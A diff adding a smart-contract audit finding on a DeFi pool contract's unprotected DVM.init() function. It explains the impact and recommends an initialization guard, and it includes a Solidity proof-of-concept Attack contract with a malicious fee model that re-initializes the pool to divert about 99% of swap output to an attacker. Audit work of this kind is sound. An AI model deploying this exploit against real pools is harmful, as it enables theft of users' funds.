@@ -1,0 +1,80 @@
+# Access Control Analysis
+
+## Identified Access Control Issues
+
+### 1. `DVM.init()` function — Missing Access Control
+
+**Location:** `DVM.sol`, contract `DVM`, function `init` (also duplicated in `MainContractFlattened.sol`).
+
+**Reason:**
+The `init()` function is declared `external` with no access control modifier and no `initialized` flag check. It sets critical state variables including:
+
+- `_BASE_TOKEN_`, `_QUOTE_TOKEN_` (token addresses)
+- `_I_`, `_K_` (price curve parameters)
+- `_LP_FEE_RATE_`, `_MT_FEE_RATE_MODEL_` (fee configuration)
+- `_MAINTAINER_` (the address that receives `mtFee` in `sellBase`/`sellQuote`/`flashLoan`)
+- `_IS_OPEN_TWAP_`, `_BLOCK_TIMESTAMP_LAST_`
+- `name`, `symbol`, `decimals`, `DOMAIN_SEPARATOR`
+
+There is no `notInitialized` check (unlike `InitializableOwnable.initOwner` in the same codebase) and no `onlyOwner` check.
+
+**Impact:** Any external account can call `init()` at any time and:
+- Re-point `_BASE_TOKEN_` / `_QUOTE_TOKEN_` to attacker-controlled tokens, breaking pool accounting and enabling theft of real reserves via subsequent `sync()` / `sellBase` / `sellQuote` calls.
+- Set `_MAINTAINER_` to themselves so they receive `mtFee` for every trade and flash loan.
+- Set `_MT_FEE_RATE_MODEL_` to a malicious contract that returns arbitrary fee rates (including extremely high ones), allowing the attacker to drain almost all swap output as `mtFee` to the attacker-controlled `_MAINTAINER_`.
+- Reset `_I_` / `_K_` to manipulate the pricing curve and arbitrage against existing reserves.
+- Reset `name`, breaking `DOMAIN_SEPARATOR` consistency / EIP-712 permits.
+
+### 2. Proof of Concept
+
+```solidity
+// Assume DVM at address `pool` has been deployed and properly initialized 
+// with real reserves and an honest _MAINTAINER_.
+contract Attack {
+    function pwn(DVM pool, address realBase, address realQuote) external {
+        // Re-initialize with attacker as maintainer and a malicious fee model
+        // that returns 99% mtFee.
+        pool.init(
+            address(this),                    // attacker is _MAINTAINER_
+            realBase,
+            realQuote,
+            0,                                // lpFeeRate
+            address(new MaliciousFeeModel()), // returns ~1e18 fee rate
+            1,                                // i
+            0,                                // k
+            false
+        );
+    }
+}
+contract MaliciousFeeModel {
+    function getFeeRate(address) external pure returns (uint256) {
+        return 9.9e17; // 99% fee → almost all swap output goes to attacker
+    }
+}
+```
+
+After this call, every subsequent `sellBase` / `sellQuote` / `flashLoan` will route the bulk of the swap output to the attacker via `_transferQuoteOut(_MAINTAINER_, mtFee)` / `_transferBaseOut(_MAINTAINER_, mtFee)`.
+
+### 3. Recommendation
+
+Add an initialization guard analogous to the project's own `InitializableOwnable.notInitialized` modifier:
+
+```solidity
+function init(...) external {
+    require(!_INITIALIZED_, "ALREADY_INITIALIZED");
+    _INITIALIZED_ = true;
+    ...
+}
+```
+
+Or restrict it to the factory/owner that is supposed to deploy this clone proxy.
+
+---
+
+## Summary
+
+| # | Function | File / Line region | Issue |
+|---|----------|--------------------|-------|
+| 1 | `DVM.init(...)` | `DVM.sol` (contract `DVM`, the `init` function) and the same in `MainContractFlattened.sol` | No access control / no initialized flag — anyone can re-initialize the pool, set `_MAINTAINER_` and `_MT_FEE_RATE_MODEL_`, swap token addresses, and drain trade fees. |
+
+No other state-modifying external functions in these files (`sync`, `sellBase`, `sellQuote`, `flashLoan`, `buyShares`, `sellShares`, `transfer`, `transferFrom`, `approve`, `permit`) lack appropriate caller validation; their logic relies on per-caller balances/allowances/signatures. The single critical access-control flaw is the unprotected `init()`.
